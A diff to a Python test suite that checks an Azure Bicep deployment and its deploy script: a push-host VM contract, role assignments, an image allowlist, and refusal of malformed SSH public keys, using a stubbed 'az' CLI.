+    "wi27-image-under-another-key": {"BCP037"},  # imageName is not in Bicep's Container type; the contract must not rely on that
+    "wi27-image-split-by-concat-under-another-key": {"prefer-interpolation"},  # the linter prefers '${a}${b}'; ARM accepts concat()
+    "wi27-r3-registry-less-tag-passed-to-the-image": {"no-unused-vars"},  # the pinned image variable loses its consumer
+    "wi27-r3-file-variable-at-the-image-path": {"no-unused-vars"},  # likewise
+    "wi27-r3-user-function-at-the-image-path": {"no-unused-vars"},  # likewise
 }
+
+# Fix round 3: mutations that a deliberately wrong expression-path matcher lets through, so the
+# exact matcher is shown to be load-bearing (test_tree_contract_rejects_mutation runs the check
+# with each, expects it to PASS, then expects the real matcher to fail it).
+MATCHER_SLIPS = {"wi27-r3-expression-at-a-non-allowlisted-path": _aca_expression_path_prefix_match}
 
 
 def _edit(path: Path, old: str, new: str) -> None:
@@ -3551,6 +4913,9 @@ def test_tree_contract_rejects_mutation(mutation, tmp_path):
     tpl, diagnostics = _build(scratch / "main.bicep")
     codes = set(re.findall(r"\b(?:Warning|Error) ([\w-]+):", diagnostics))
     assert codes == MUTATION_WARNINGS.get(mutation, set()), f"unexpected diagnostics:\n{diagnostics}"
+    if mutation in MATCHER_SLIPS:
+        # The wrong matcher passes the mutated tree: the allowlist is not satisfied by pattern-chasing.
+        _check_image_allowlist(tpl, path_allowed=MATCHER_SLIPS[mutation])
     with pytest.raises(AssertionError, match=message):
         if check in SOURCE_CHECKS:
             SOURCE_CHECKS[check](scratch / "main.bicep")
@@ -3592,7 +4957,8 @@ def test_gateway_static_ip_guard_evaluates_offline(case, tmp_path):
     scratch = tmp_path / "infra"
     shutil.copytree(INFRA, scratch)
     params = scratch / "guard.bicepparam"
-    params.write_text(f"using 'main.bicep'\nparam gatewayStaticIp = '{value}'\n")
+    params.write_text(f"using 'main.bicep'\nparam gatewayStaticIp = '{value}'\n"
+                      f"param pushHostSshPublicKey = '{PLACEHOLDER_SSH_PUBLIC_KEY}'\n")
     cli = _bicep_cmd()
     if cli[0] == "az":
         pytest.fail("this test needs the standalone Bicep CLI (`bicep snapshot`)")
@@ -3665,6 +5031,7 @@ def test_every_contract_check_is_shown_to_bite():
     assert not (compiled | synthetic) - checks, f"mutations of unknown checks: {sorted((compiled | synthetic) - checks)}"
     assert synthetic - compiled == {"deployments_inline"}, f"checks shown only synthetically: {sorted(synthetic - compiled)}"
     assert set(MUTATION_WARNINGS) <= set(MUTATIONS), sorted(set(MUTATION_WARNINGS) - set(MUTATIONS))
+    assert set(MATCHER_SLIPS) <= set(MUTATIONS), sorted(set(MATCHER_SLIPS) - set(MUTATIONS))
 
 
 # --------------------------------------------------------------------------- tree-only guard
@@ -3688,7 +5055,7 @@ TEMPLATE_ACCESS = frozenset({
         "INFRA", "CONSTANTS", "MAIN", "DEPLOY_SH", "TEMPLATES", "_BUILD_DIR", "_const", "_bicep_cmd", "_bicep_env",
         "_bicep_version", "_compile", "_build", "_diagnostics", "_source_closure", "_bicep_sources",
         # source checks (they read the source closure of a main.bicep they are given)
-        "_check_no_suppression", "_check_region_literals", "_check_source_credentials",
+        "_check_no_suppression", "_check_region_literals", "_check_source_credentials", "_check_source_images",
         # template existence, compile-only, the refusal test and the Bicep version pin
         "test_templates_exist", "test_bicep_build_is_clean", "test_build_refuses_a_module_file",
         "test_bicep_cli_is_the_pinned_version",
@@ -3853,7 +5220,8 @@ def test_no_module_file_assertions_outside_the_tree():
     expected = {
         "INFRA", "CONSTANTS", "MAIN", "DEPLOY_SH", "TEMPLATES", "_BUILD_DIR", "_const", "_bicep_cmd", "_bicep_env",
         "_bicep_version", "_compile", "_build", "_diagnostics", "_source_closure", "_bicep_sources",
-        "_check_no_suppression", "_check_region_literals", "_check_source_credentials", "test_templates_exist",
+        "_check_no_suppression", "_check_region_literals", "_check_source_credentials", "_check_source_images",
+        "test_templates_exist",
         "test_bicep_build_is_clean", "test_build_refuses_a_module_file", "test_bicep_cli_is_the_pinned_version", "_NSG_CHILD_RULE", "_OWNER_ASSIGNMENT", "_PUBLIC_IP", "_SECOND_NSG",
         "_LIST_KEYS_OUTPUT", "_FEDERATED_CREDENTIAL", "_CREDENTIAL_VALUE_OUTPUT", "_OTHER_SUBNET_OUTPUT",
         "_INGRESS_APP", "_ACR_SCOPE_MAP", "_ACR_TOKEN", "_DNS_EXTRA_RECORD", "_NSG_OUTBOUND_RULE", "MUTATIONS", "_mutate_infra", "test_tree_contract_rejects_mutation",
@@ -4001,6 +5369,10 @@ args=("$@")
 { printf '%s' "${args[0]-}"; for a in "${args[@]:1}"; do printf '\x1f%s' "$a"; done; printf '\n'; } >> "$AZ_STUB_LOG"
 case "${args[*]}" in
   "account show"*) printf 'stub-subscription\tstub-user\n' ;;
+  # WI#27: the EncryptionAtHost feature state (default Registered); AZ_STUB_FEATURE_ERROR fails the call.
+  "feature show"*)
+    if [[ -n "${AZ_STUB_FEATURE_ERROR:-}" ]]; then echo "ERROR: $AZ_STUB_FEATURE_ERROR" >&2; exit 1; fi
+    printf '%s\n' "${AZ_STUB_FEATURE_STATE-Registered}" ;;
   "deployment sub what-if"*) echo "Resource changes: (stub what-if)" ;;
   "deployment sub create"*)
     if [[ -n "${AZ_STUB_CREATE_ERROR:-}" ]]; then echo "ERROR: $AZ_STUB_CREATE_ERROR" >&2; exit 1; fi ;;
@@ -4009,6 +5381,15 @@ case "${args[*]}" in
   "deployment sub list"*)
     if [[ -n "${AZ_STUB_DEPLOYMENTS_ERROR:-}" ]]; then echo "ERROR: $AZ_STUB_DEPLOYMENTS_ERROR" >&2; exit 1; fi
     printf '%s\n' "${AZ_STUB_DEPLOYMENT_STATE-Succeeded}" ;;
+  # WI#27 fix round 1 (R9): the push host VM lookup. Deployed = AZ_STUB_VM_KEY set (its SSH public
+  # key); AZ_STUB_VM_COUNT overrides the count, AZ_STUB_VM_SHOW_ERROR fails the show. Matched
+  # before the generic resource calls below.
+  "resource list"*"Microsoft.Compute/virtualMachines"*)
+    if [[ -n "${AZ_STUB_VM_KEY:-}" ]]; then default=1; else default=0; fi
+    printf '%s\n' "${AZ_STUB_VM_COUNT-$default}" ;;
+  "resource show"*"Microsoft.Compute/virtualMachines"*)
+    if [[ -n "${AZ_STUB_VM_SHOW_ERROR:-}" ]]; then echo "ERROR: $AZ_STUB_VM_SHOW_ERROR" >&2; exit 1; fi
+    printf '%s\n' "${AZ_STUB_VM_KEY:-}" ;;
   # The gateway environment lookup. Deployed = AZ_STUB_GATEWAY_STATIC_IP set (group exists,
   # one environment, that static IP); otherwise no resource group. AZ_STUB_GROUP_EXISTS,
   # AZ_STUB_ENV_COUNT and AZ_STUB_SHOW_OUTPUT override the answers; AZ_STUB_<GROUP|LIST|SHOW>_ERROR
@@ -4031,7 +5412,8 @@ exit 0
 
 def _run_deploy(tmp_path: Path, *args: str, env_extra: dict[str, str] | None = None
                 ) -> tuple[subprocess.CompletedProcess, list[list[str]]]:
-    """Run infra/deploy.sh with a stub `az` first (and only) on PATH; return its az calls."""
+    """Run infra/deploy.sh with a stub `az` first (and only) on PATH; return its az calls. The push
+    host's SSH public key defaults to the placeholder (env_extra may override or blank it)."""
     bindir = tmp_path / "bin"
     bindir.mkdir(exist_ok=True)
     stub = bindir / "az"
@@ -4039,7 +5421,8 @@ def _run_deploy(tmp_path: Path, *args: str, env_extra: dict[str, str] | None = N
     stub.chmod(0o755)
     log = tmp_path / "az-calls.log"
     log.write_text("")
-    env = {"PATH": f"{bindir}:/usr/bin:/bin", "AZ_STUB_LOG": str(log), "HOME": str(tmp_path), **(env_extra or {})}
+    env = {"PATH": f"{bindir}:/usr/bin:/bin", "AZ_STUB_LOG": str(log), "HOME": str(tmp_path),
+           "LF_POC_PUSH_HOST_SSH_PUBLIC_KEY": PLACEHOLDER_SSH_PUBLIC_KEY, **(env_extra or {})}
     proc = subprocess.run(["bash", str(DEPLOY_SH), *args], capture_output=True, text=True,
                           env=env, stdin=subprocess.DEVNULL, timeout=60)
     calls = [line.split("\x1f") for line in log.read_text().splitlines()]
@@ -4048,6 +5431,13 @@ def _run_deploy(tmp_path: Path, *args: str, env_extra: dict[str, str] | None = N
 
 def _is(call: list[str], *prefix: str) -> bool:
     return call[:len(prefix)] == list(prefix)
+
+
+def _params(call: list[str]) -> list[str]:
+    """The values of a call's one --parameters list (up to the next --option)."""
+    assert call.count("--parameters") == 1, call
+    rest = call[call.index("--parameters") + 1:]
+    return rest[:next((i for i, a in enumerate(rest) if a.startswith("--")), len(rest))]
 
 
 def test_deploy_script_is_executable_and_parses():
@@ -4147,8 +5537,10 @@ def test_deploy_script_help_shows_the_second_pass_variable(tmp_path):
 
 
 def _lookups(calls: list[list[str]]) -> list[list[str]]:
-    """The read-only gateway-environment lookup calls, as (verb, subverb) prefixes."""
-    return [c[:2] for c in calls if c[0] in ("group", "resource")]
+    """The read-only lookup calls (gateway environment and, since WI#27 fix round 1, the push host
+    VM), as (verb, subverb[, the VM type]) prefixes."""
+    return [c[:2] + (["vm"] if "Microsoft.Compute/virtualMachines" in c else [])
+            for c in calls if c[0] in ("group", "resource")]
 
 
 def test_deploy_script_first_pass_without_a_resource_group(tmp_path):
@@ -4156,7 +5548,8 @@ def test_deploy_script_first_pass_without_a_resource_group(tmp_path):
     defaults (gateway rules on the subnet); nothing else is looked up."""
     proc, calls = _run_deploy(tmp_path, "--apply")
     assert proc.returncode == 0, proc.stderr
-    assert not any("--parameters" in c for c in calls), calls
+    for call in (c for c in calls if c[0] == "deployment" and c[2] in ("what-if", "create")):
+        assert _params(call) == [f"pushHostSshPublicKey={PLACEHOLDER_SSH_PUBLIC_KEY}"], call
     assert "first pass" in proc.stdout, proc.stdout
     assert _lookups(calls) == [["group", "exists"]], calls
     _assert_no_side_effect_calls(calls)
@@ -4167,11 +5560,12 @@ def test_deploy_script_first_pass_with_the_resource_group_but_no_environment(tmp
     environment is listed by its name from main.bicep and never shown."""
     proc, calls = _run_deploy(tmp_path, "--apply", env_extra={"AZ_STUB_GROUP_EXISTS": "true", "AZ_STUB_ENV_COUNT": "0"})
     assert proc.returncode == 0, proc.stderr
-    assert not any("--parameters" in c for c in calls), calls
+    assert not any(a.startswith("gatewayStaticIp=") for c in calls for a in c), calls
     assert "first pass" in proc.stdout, proc.stdout
-    assert _lookups(calls) == [["group", "exists"], ["resource", "list"]], calls
-    (listing,) = [c for c in calls if _is(c, "resource", "list")]
+    assert _lookups(calls) == [["group", "exists"], ["resource", "list"], ["resource", "list", "vm"]], calls
+    (listing, vm_listing) = [c for c in calls if _is(c, "resource", "list")]
     assert "length([?name=='cae-lf-agent-poc'])" in listing, listing
+    assert "length([?name=='vm-lf-push'])" in vm_listing, vm_listing
     _assert_no_side_effect_calls(calls)
 
 
@@ -4179,7 +5573,8 @@ def test_deploy_script_reads_the_deployed_static_ip_only_when_the_environment_ex
     proc, calls = _run_deploy(tmp_path, env_extra={"AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200",
                                                    "LF_POC_GATEWAY_STATIC_IP": "10.40.0.200"})
     assert proc.returncode == 0, proc.stderr
-    assert _lookups(calls) == [["group", "exists"], ["resource", "list"], ["resource", "show"]], calls
+    assert _lookups(calls) == [["group", "exists"], ["resource", "list"], ["resource", "show"],
+                               ["resource", "list", "vm"]], calls
     (show,) = [c for c in calls if _is(c, "resource", "show")]
     assert "cae-lf-agent-poc" in show and "properties.staticIp" in show, show
     _assert_no_side_effect_calls(calls)
@@ -4240,9 +5635,7 @@ def test_deploy_script_second_pass_passes_the_static_ip_to_what_if_and_create(tm
     assert [c[:3] for c in deploys] == [["deployment", "sub", "what-if"], ["deployment", "sub", "create"],
                                         ["deployment", "sub", "list"]], calls
     for call in deploys[:2]:
-        i = call.index("--parameters")
-        assert call[i + 1] == "gatewayStaticIp=10.40.0.200", call
-        assert call.count("--parameters") == 1, call
+        assert _params(call) == [f"pushHostSshPublicKey={PLACEHOLDER_SSH_PUBLIC_KEY}", "gatewayStaticIp=10.40.0.200"], call
     _assert_no_side_effect_calls(calls)
 
 
@@ -4294,7 +5687,7 @@ def test_deploy_script_dry_run_warns_when_the_variable_is_unset(tmp_path):
     assert proc.returncode == 0, proc.stderr
     assert "WARNING" in proc.stderr and "--apply would refuse" in proc.stderr, proc.stderr
     assert [c[:3] for c in calls if c[0] == "deployment"] == [["deployment", "sub", "what-if"]], calls
-    assert not any("--parameters" in c for c in calls), calls
+    assert not any(a.startswith("gatewayStaticIp=") for c in calls for a in c), calls
 
 
 def test_deploy_script_refuses_a_static_ip_before_the_environment_exists(tmp_path):
@@ -4332,11 +5725,122 @@ def _assert_no_side_effect_calls(calls: list[list[str]]) -> None:
         if c[0] == "deployment":
             assert c[1:3] in (["sub", "what-if"], ["sub", "create"], ["sub", "list"]), (
                 f"unexpected deployment call: {c}")
+        # WI#27: the one feature call is the read-only EncryptionAtHost lookup (never a register).
+        if c[0] == "feature":
+            assert _is(c, "feature", "show") and "EncryptionAtHost" in c, f"deploy.sh may only read the feature: {c}"
         # Besides these, only the template build (`az <cli> build`) runs.
-        assert c[0] in ("account", "deployment", "group", "resource") or c[1:2] == ["build"], f"unexpected az call: {c}"
-        if c[0] in ("account", "deployment", "group", "resource"):
+        assert c[0] in ("account", "deployment", "group", "resource", "feature") or c[1:2] == ["build"], (
+            f"unexpected az call: {c}")
+        if c[0] in ("account", "deployment", "group", "resource", "feature"):
             i = c.index("--subscription")
             assert c[i + 1] == "development-platfrom-st", c
+
+
+# WI#27: push host key values the script refuses before any az call: value -> stderr fragment.
+_BAD_PUSH_KEYS = {
+    "unset": ("", "LF_POC_PUSH_HOST_SSH_PUBLIC_KEY is not set"),
+    "private-key": ("-----BEGIN OPENSSH PRIVATE KEY-----", "is not a one-line OpenSSH public key"),
+    "private-in-comment": (PLACEHOLDER_SSH_PUBLIC_KEY + " PRIVATE", "is not a one-line OpenSSH public key"),
+    "two-lines": (PLACEHOLDER_SSH_PUBLIC_KEY + "\n" + PLACEHOLDER_SSH_PUBLIC_KEY, "is not a one-line OpenSSH public key"),
+    "other-type": ("ssh-dss AAAAB3NzaC1kc3M=", "is not a one-line OpenSSH public key"),
+    "not-base64": ("ssh-ed25519 not*base64", "is not a one-line OpenSSH public key"),
+    "a-password": ("hunter2", "is not a one-line OpenSSH public key"),
+}
+
+
+@pytest.mark.parametrize("case", sorted(_BAD_PUSH_KEYS))
+def test_deploy_script_refuses_a_bad_push_host_key_before_any_az_call(case, tmp_path):
+    value, message = _BAD_PUSH_KEYS[case]
+    for args in ((), ("--apply",)):
+        proc, calls = _run_deploy(tmp_path, *args, env_extra={"LF_POC_PUSH_HOST_SSH_PUBLIC_KEY": value})
+        assert proc.returncode == 1, proc.stdout
+        assert message in proc.stderr, proc.stderr
+        assert calls == [], calls
+
+
+def test_deploy_script_accepts_a_commented_push_host_key(tmp_path):
+    key = PLACEHOLDER_SSH_PUBLIC_KEY + " lf-push-placeholder"
+    proc, calls = _run_deploy(tmp_path, env_extra={"LF_POC_PUSH_HOST_SSH_PUBLIC_KEY": key})
+    assert proc.returncode == 0, proc.stderr
+    (what_if,) = [c for c in calls if _is(c, "deployment", "sub", "what-if")]
+    assert _params(what_if) == [f"pushHostSshPublicKey={key}"], what_if
+    assert key not in proc.stdout + proc.stderr, "the key is passed to az, not printed"
+
+
+@pytest.mark.parametrize("env_extra", [{"AZ_STUB_FEATURE_STATE": "NotRegistered"}, {"AZ_STUB_FEATURE_STATE": "Registering"},
+                                       {"AZ_STUB_FEATURE_STATE": ""}, {"AZ_STUB_FEATURE_ERROR": "(AuthorizationFailed) stub"}],
+                         ids=["not-registered", "registering", "empty", "lookup-error"])
+def test_deploy_script_apply_refuses_without_encryption_at_host(env_extra, tmp_path):
+    """WI#27: the push host sets encryption at host. Unless the subscription feature reads back as
+    exactly Registered, --apply stops before any deployment call (a failed deployment could leave
+    the firewall running) and names the operator's one-time fix; a dry run warns and previews."""
+    proc, calls = _run_deploy(tmp_path, "--apply", env_extra=env_extra)
+    assert proc.returncode == 1, proc.stdout
+    assert "Microsoft.Compute/EncryptionAtHost" in proc.stderr and "az feature register" in proc.stderr, proc.stderr
+    assert not any(c[0] == "deployment" for c in calls), calls
+    _assert_no_side_effect_calls(calls)
+    proc, calls = _run_deploy(tmp_path, env_extra=env_extra)
+    assert proc.returncode == 0, proc.stderr
+    assert "WARNING" in proc.stderr and "--apply would refuse" in proc.stderr, proc.stderr
+    assert [c[:3] for c in calls if c[0] == "deployment"] == [["deployment", "sub", "what-if"]], calls
+    _assert_no_side_effect_calls(calls)
+
+
+# WI#27 fix round 1 (R9): a second syntactically valid ed25519 public key that is not the placeholder
+# (its 32 key bytes are 0x11 each; nobody holds a private key for it). Never key material.
+OTHER_SSH_PUBLIC_KEY = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIBERERERERERERERERERERERERERERERERERERERERERE"
+# The resource group exists, the gateway environment does not: a first pass that still looks the VM up.
+_RG_WITHOUT_ENV = {"AZ_STUB_GROUP_EXISTS": "true", "AZ_STUB_ENV_COUNT": "0"}
+
+
+def test_deploy_script_apply_refuses_a_push_host_key_that_differs_from_the_deployed_one(tmp_path):
+    """WI#27 fix round 1 (R9): Azure does not change a VM's SSH keys in place, so with the push host
+    deployed under another key --apply stops before any deployment call (a dry run warns and
+    previews). Neither key is ever printed."""
+    env = {**_RG_WITHOUT_ENV, "AZ_STUB_VM_KEY": OTHER_SSH_PUBLIC_KEY}
+    proc, calls = _run_deploy(tmp_path, "--apply", env_extra=env)
+    assert proc.returncode == 1, proc.stdout
+    assert "differs from the key deployed on vm-lf-push" in proc.stderr, proc.stderr
+    assert not any(c[0] == "deployment" for c in calls), calls
+    (show,) = [c for c in calls if _is(c, "resource", "show")]
+    assert "vm-lf-push" in show and "properties.osProfile.linuxConfiguration.ssh.publicKeys[0].keyData" in show, show
+    for key in (OTHER_SSH_PUBLIC_KEY, PLACEHOLDER_SSH_PUBLIC_KEY):
+        assert key.split()[1] not in proc.stdout + proc.stderr, "an SSH key was printed"
+    _assert_no_side_effect_calls(calls)
+    proc, calls = _run_deploy(tmp_path, env_extra=env)
+    assert proc.returncode == 0, proc.stderr
+    assert "WARNING" in proc.stderr and "--apply would refuse" in proc.stderr, proc.stderr
+    assert [c[:3] for c in calls if c[0] == "deployment"] == [["deployment", "sub", "what-if"]], calls
+    for key in (OTHER_SSH_PUBLIC_KEY, PLACEHOLDER_SSH_PUBLIC_KEY):
+        assert key.split()[1] not in proc.stdout + proc.stderr, "an SSH key was printed"
+    _assert_no_side_effect_calls(calls)
+
+
+def test_deploy_script_accepts_the_deployed_push_host_key_whatever_its_comment(tmp_path):
+    """The keys are compared by type and body: the same key with another comment is the same key."""
+    env = {**_RG_WITHOUT_ENV, "AZ_STUB_VM_KEY": PLACEHOLDER_SSH_PUBLIC_KEY + " someone@somewhere"}
+    proc, calls = _run_deploy(tmp_path, "--apply", env_extra=env)
+    assert proc.returncode == 0, proc.stderr
+    assert "differs" not in proc.stderr, proc.stderr
+    assert _lookups(calls) == [["group", "exists"], ["resource", "list"], ["resource", "list", "vm"],
+                               ["resource", "show", "vm"]], calls
+    _assert_no_side_effect_calls(calls)
+
+
+@pytest.mark.parametrize("env_extra, message", [
+    ({"AZ_STUB_VM_COUNT": "1"}, "exists but reports no usable SSH public key"),
+    ({"AZ_STUB_VM_KEY": "None"}, "exists but reports no usable SSH public key"),
+    ({"AZ_STUB_VM_COUNT": "2"}, "unexpected count of virtual machines named vm-lf-push"),
+    ({"AZ_STUB_VM_KEY": PLACEHOLDER_SSH_PUBLIC_KEY, "AZ_STUB_VM_SHOW_ERROR": "(AuthorizationFailed) stub"},
+     "could not read push host vm-lf-push's SSH public key"),
+], ids=["empty-key", "none-key", "two-vms", "show-error"])
+def test_deploy_script_stops_on_an_unclear_push_host_lookup(env_extra, message, tmp_path):
+    for args in ((), ("--apply",)):
+        proc, calls = _run_deploy(tmp_path, *args, env_extra={**_RG_WITHOUT_ENV, **env_extra})
+        assert proc.returncode == 1, (args, proc.stdout)
+        assert message in proc.stderr, (args, proc.stderr)
+        assert not any(c[0] == "deployment" for c in calls), calls
+        _assert_no_side_effect_calls(calls)
 
 
 def test_gate_protects_infra():
@@ -4458,7 +5962,8 @@ def _check_what_if_firewall(by_type: dict, subnet_ids: dict[str, str], prefixes:
         assert rcg["id"].lower().startswith(policy["id"].lower() + "/rulecollectiongroups/"), (
             f"rule collection group is not on the policy: {rcg['id']}")
         groups[rcg["name"]] = rcg.get("properties") or {}
-    back = {prefixes[ACA_SUBNET_NAME]: "<infra>", prefixes[SANDBOX_SUBNET_NAME]: "<sandbox>"}
+    back = {prefixes[ACA_SUBNET_NAME]: "<infra>", prefixes[SANDBOX_SUBNET_NAME]: "<sandbox>",
+            prefixes[BUILD_SUBNET_NAME]: "<build>"}
     rules = _firewall_rules(groups, lambda values: [back.get(v, v) for v in values])
     _check_firewall_fqdns(rules)
     assert set(rules) == set(EXPECTED_FIREWALL_RULES), f"firewall rule collection groups drifted: {sorted(rules)}"
@@ -4580,6 +6085,49 @@ def _check_what_if_workspaces(by_type: dict) -> dict[str, dict]:
     return laws
 
 
+# How what-if shows a value it masks (the push host's SSH key path and data, its customData).
+WHAT_IF_MASK = "*******"
+
+
+def _check_what_if_push_host(by_type: dict, subnet_ids: dict[str, str], push_id: str) -> None:
+    """Mirrors _check_push_host on resolved values: the VM's one NIC in snet-build with no public
+    IP, the pinned size, image version, security profile and key-only login, and exactly the push
+    identity attached. (What-if masks the SSH key's path and data.)"""
+    (vm,) = by_type["Microsoft.Compute/virtualMachines"]
+    (nic,) = by_type["Microsoft.Network/networkInterfaces"]
+    ipcs = (nic.get("properties") or {}).get("ipConfigurations") or []
+    for ipc in ipcs:
+        assert not (ipc.get("properties") or {}).get("publicIPAddress"), (
+            f"push host NIC carries a public IP: {ipc['properties']['publicIPAddress']}")
+    assert len(ipcs) == 1, f"push host NIC IP configurations drifted: {ipcs}"
+    got = (((ipcs[0].get("properties") or {}).get("subnet") or {}).get("id") or "").lower()
+    assert got == subnet_ids[BUILD_SUBNET_NAME], f"push host NIC is not in {BUILD_SUBNET_NAME}: {got}"
+    vp = vm.get("properties") or {}
+    nics = [(n.get("id") or "").lower() for n in (vp.get("networkProfile") or {}).get("networkInterfaces") or []]
+    assert nics == [nic["id"].lower()], f"push host NICs drifted: {nics}"
+    os_profile = vp.get("osProfile") or {}
+    linux = os_profile.get("linuxConfiguration") or {}
+    assert linux.get("disablePasswordAuthentication") is True and not os_profile.get("adminPassword"), (
+        f"push host allows password login: {linux.get('disablePasswordAuthentication')!r}")
+    image = (vp.get("storageProfile") or {}).get("imageReference") or {}
+    assert isinstance(image.get("version"), str) and PINNED_IMAGE_VERSION.fullmatch(image["version"]), (
+        f"push host OS image is not pinned by version: {image.get('version')!r}")
+    assert {k: image.get(k) for k in PUSH_HOST_IMAGE} == PUSH_HOST_IMAGE, (
+        f"push host OS image drifted: {image}")
+    assert (vp.get("hardwareProfile") or {}).get("vmSize") == PUSH_HOST_SIZE, f"push host size drifted: {vp.get('hardwareProfile')}"
+    sec = vp.get("securityProfile") or {}
+    assert {k: sec.get(k) for k in PUSH_HOST_SECURITY} == PUSH_HOST_SECURITY, f"push host security profile drifted: {sec}"
+    ident = vm.get("identity") or {}
+    attached = sorted(k.lower() for k in (ident.get("userAssignedIdentities") or {}))
+    assert ident.get("type") == "UserAssigned" and attached == [push_id], f"push host identity drifted: {ident}"
+    # The cloud-init (fix round 1, S-M1): what-if masks customData; a payload that shows it must
+    # carry exactly the pinned bytes.
+    custom_data = os_profile.get("customData")
+    assert custom_data, "push host has no cloud-init customData"
+    if custom_data != WHAT_IF_MASK:
+        _check_cloud_init(custom_data)
+
+
 def _check_what_if(result: dict, sub_id: str, gateway_static_ip: str = "") -> None:
     """What-if contract, valid both before the first deploy (all Create) and on an already
     deployed RG (NoChange / Modify, plus Ignore for resources not in the template).
@@ -4621,9 +6169,11 @@ def _check_what_if(result: dict, sub_id: str, gateway_static_ip: str = "") -> No
             # Mirrors _check_placement: only the GLOBAL_LOCATION_TYPES are 'global'.
             want = "global" if after.get("type") in GLOBAL_LOCATION_TYPES else location
             assert after["location"] == want, f"resource placed outside {want}: {rid} location={after['location']}"
-        # Mirrors _check_identities. A read-back may report an explicit `None` identity.
-        assert (after.get("identity") or {}).get("type", "None") == "None", (
-            f"resource carries a managed identity block: {rid}: {after['identity']}")
+        # Mirrors _check_identities. A read-back may report an explicit `None` identity. The push
+        # host VM alone carries one (exactly the push identity; _check_what_if_push_host).
+        if after.get("type") != "Microsoft.Compute/virtualMachines":
+            assert (after.get("identity") or {}).get("type", "None") == "None", (
+                f"resource carries a managed identity block: {rid}: {after['identity']}")
         by_type.setdefault(after["type"], []).append(after)
         change_types[after["id"].lower()] = ct
 
@@ -4663,6 +6213,10 @@ def _check_what_if(result: dict, sub_id: str, gateway_static_ip: str = "") -> No
     for name in (ACA_SUBNET_NAME, SANDBOX_SUBNET_NAME):
         delegated = [d["properties"]["serviceName"] for d in subnets[name].get("delegations") or []]
         assert delegated == ["Microsoft.App/environments"], f"subnet {name} delegation drifted: {delegated}"
+    assert not subnets[BUILD_SUBNET_NAME].get("delegations"), (
+        f"push host subnet is delegated: {subnets[BUILD_SUBNET_NAME]['delegations']}")
+    assert subnets[BUILD_SUBNET_NAME].get("defaultOutboundAccess") is False, (
+        f"push host subnet has default outbound access: {subnets[BUILD_SUBNET_NAME].get('defaultOutboundAccess')!r}")
     assert subnets[PE_SUBNET_NAME].get("privateEndpointNetworkPolicies") == "Enabled", (
         f"private-endpoint subnet network policies drifted: {subnets[PE_SUBNET_NAME].get('privateEndpointNetworkPolicies')!r}")
     assert not subnets[PE_SUBNET_NAME].get("delegations"), (
@@ -4684,6 +6238,7 @@ def _check_what_if(result: dict, sub_id: str, gateway_static_ip: str = "") -> No
 
     # Resolved NSGs: the same contract, now with real values.
     subst = {"<infra>": prefixes[ACA_SUBNET_NAME], "<sandbox>": prefixes[SANDBOX_SUBNET_NAME], "<gateway>": gateway,
+             "<build>": prefixes[BUILD_SUBNET_NAME],
              **{f"<{k}>": EXPECTED_ENDPOINT_IPS[v] for k, v in (
                  ("registry-ip", "registryEndpointIp"), ("data-ip", "registryDataEndpointIp"),
                  ("sandbox-registry-ip", "sandboxRegistryEndpointIp"),
@@ -4836,28 +6391,54 @@ def _check_what_if(result: dict, sub_id: str, gateway_static_ip: str = "") -> No
         assert glink["properties"].get("resolutionPolicy", "Default") == "Default", (
             f"gateway DNS link falls back to internet resolution: {glink['properties'].get('resolutionPolicy')!r}")
 
-    # Resolved role assignments: AcrPull on the gateway registry, one per pull identity.
+    # Resolved role assignments: AcrPull on the gateway registry, one per pull identity; AcrPush
+    # (WI#27) on each registry, for the push identity alone.
     identities = {i["id"].lower(): i for i in by_type["Microsoft.ManagedIdentity/userAssignedIdentities"]}
-    assert {i["name"] for i in identities.values()} == PULL_IDENTITY_NAMES
-    granted = set()
+    assert {i["name"] for i in identities.values()} == IDENTITY_NAMES, f"identities drifted: {sorted(i['name'] for i in identities.values())}"
+    push_id = next(iid for iid, i in identities.items() if i["name"] == PUSH_IDENTITY_NAME)
+    pulled, pushed = set(), []
     for ra in by_type["Microsoft.Authorization/roleAssignments"]:
-        assert ra["id"].lower().startswith(registries["gateway"]["id"].lower() + "/providers/microsoft.authorization/"), (
-            f"role assignment not scoped to the registry: {ra['id']}")
-        assert ra["properties"]["roleDefinitionId"].lower().endswith(
-            f"/roleDefinitions/{ACR_PULL_ROLE_ID}".lower()), f"role is not AcrPull: {ra['properties']['roleDefinitionId']}"
         principal = ra["properties"]["principalId"]
         # Before the first deploy the principal is a reference to the identity; afterwards it
         # is that identity's resolved principal id.
         match = [iid for iid, i in identities.items()
                  if iid in principal.lower() or principal == i.get("properties", {}).get("principalId")]
-        assert len(match) == 1, f"AcrPull principal is not one of the pull identities: {principal}"
-        granted.add(match[0])
-    assert granted == set(identities), "AcrPull does not cover exactly the two identities"
+        assert len(match) == 1, f"role assignment principal is not one of the PoC identities: {principal}"
+        role = ra["properties"]["roleDefinitionId"].lower()
+        if match[0] == push_id:
+            assert role.endswith(f"/roleDefinitions/{ACR_PUSH_ROLE_ID}".lower()), f"push identity role is not AcrPush: {role}"
+            scope = [r for r, acr in registries.items()
+                     if ra["id"].lower().startswith(acr["id"].lower() + "/providers/microsoft.authorization/")]
+            assert scope, f"AcrPush not scoped to a registry: {ra['id']}"
+            pushed.append(scope[0])
+            continue
+        assert role.endswith(f"/roleDefinitions/{ACR_PULL_ROLE_ID}".lower()), (
+            f"role is not AcrPull: {ra['properties']['roleDefinitionId']}")
+        assert ra["id"].lower().startswith(registries["gateway"]["id"].lower() + "/providers/microsoft.authorization/"), (
+            f"role assignment not scoped to the registry: {ra['id']}")
+        pulled.add(match[0])
+    assert pulled == set(identities) - {push_id}, "AcrPull does not cover exactly the two pull identities"
+    assert sorted(pushed) == sorted(REGISTRIES), f"AcrPush is not on exactly the two registries: {pushed}"
+
+    # WI#27: the push host.
+    _check_what_if_push_host(by_type, subnet_ids, push_id)
 
     # WI#16: the DNS resolver policy, the flow log and its storage, the probe job.
     _check_what_if_dns(by_type, vnet, registries, envs[GATEWAY_ENV], first_deploy)
     _check_what_if_flow_log(by_type, flow_log_id, subnet_ids)
     _check_what_if_probe_job(by_type, envs)
+    # WI#27 / R-IMAGE-ALLOWLIST: every container image reference in the resolved payloads.
+    allowlist = image_allowlist.parse_image_allowlist(IMAGE_ALLOWLIST_FILE.read_text())
+    # Fix round 3: Microsoft.App payloads get the same case-insensitive rules (ASCII keys, unique
+    # after case-folding; every `image` value a listed digest; image-shaped literals under any key)
+    # and no expression at all, since a what-if payload is resolved (an unresolved reference() fails).
